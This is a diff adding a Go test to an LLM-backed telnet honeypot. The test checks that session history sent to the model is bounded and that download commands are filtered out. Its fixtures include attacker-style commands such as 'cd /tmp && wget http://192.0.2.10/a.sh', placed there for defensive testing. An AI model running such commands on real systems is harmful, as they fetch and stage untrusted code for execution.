@@ -1,9 +1,14 @@
 package TELNET
 
 import (
+	"encoding/json"
+	"fmt"
 	"io"
 	"net"
+	"net/http"
+	"net/http/httptest"
 	"regexp"
+	"strings"
 	"testing"
 	"time"
 
@@ -79,6 +84,51 @@ func TestHandleTelnetConnection_Deadline(t *testing.T) {
 		}
 		client.Close()
 	}
+}
+
+// However long the history is, the model gets a small part of it. All of it stays
+// in the store.
+func TestHistory_Bounded(t *testing.T) {
+	original := pause
+	defer func() { pause = original }()
+	pause = func(*patientConn, time.Duration) {}
+	requests := make(chan []plugins.Message, 8)
+	model := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		var request plugins.Request
+		_ = json.NewDecoder(r.Body).Decode(&request)
+		requests <- request.Messages
+		_ = json.NewEncoder(w).Encode(plugins.Response{Message: plugins.Message{Role: "assistant", Content: "model-answer"}})
+	}))
+	defer model.Close()
+	svc := parser.GideonServiceConfiguration{
+		Protocol: "telnet", Address: "127.0.0.1:2323", PasswordRegex: ".*", ServerName: "web01",
+		Commands: []parser.Command{{Regex: regexp.MustCompile("^(.+)$"), Plugin: plugins.LLMPluginName}},
+		Plugin:   parser.Plugin{LLMProvider: "ollama", LLMModel: "synthetic", Host: model.URL + "/api/chat"},
+	}
+
+	const key, entries = "TELNET127.0.0.1 admin", 9000
+	strategy := newTelnetStrategy()
+	for i := range entries / 2 {
+		command := fmt.Sprintf("wget http://192.0.2.10/%d http://192.0.2.11/%d http://192.0.2.12/%d", i, i, i)
+		if i%2 == 0 {
+			command = "echo " + strings.Repeat("long ", 500)
+		}
+		strategy.Sessions.Append(key, plugins.Message{Role: "user", Content: command}, plugins.Message{Role: "assistant", Content: "done"})
+	}
+	started := time.Now()
+	handleTelnetConnection(newScriptedConn("admin\npass\ncd /tmp && wget http://192.0.2.10/a.sh\nls -la\n"), svc, &mockTracer{}, strategy)
+	assert.Less(t, time.Since(started), 15*time.Second)
+	require.Len(t, requests, 1)
+	got, size := <-requests, 0
+	for _, m := range got[1:] {
+		size += len(m.Content)
+		assert.NotContains(t, m.Content, "wget")
+		assert.NotContains(t, m.Content, "192.0.2.")
+	}
+	assert.LessOrEqual(t, len(got), 104, "with the start of the conversation and the command")
+	assert.LessOrEqual(t, size, 65<<10)
+	assert.Equal(t, "cd /tmp\nls -la", got[len(got)-1].Content)
+	assert.Len(t, strategy.Sessions.Query(key), entries+4)
 }
 
 // Only the download waits, and it is recorded after the client left.
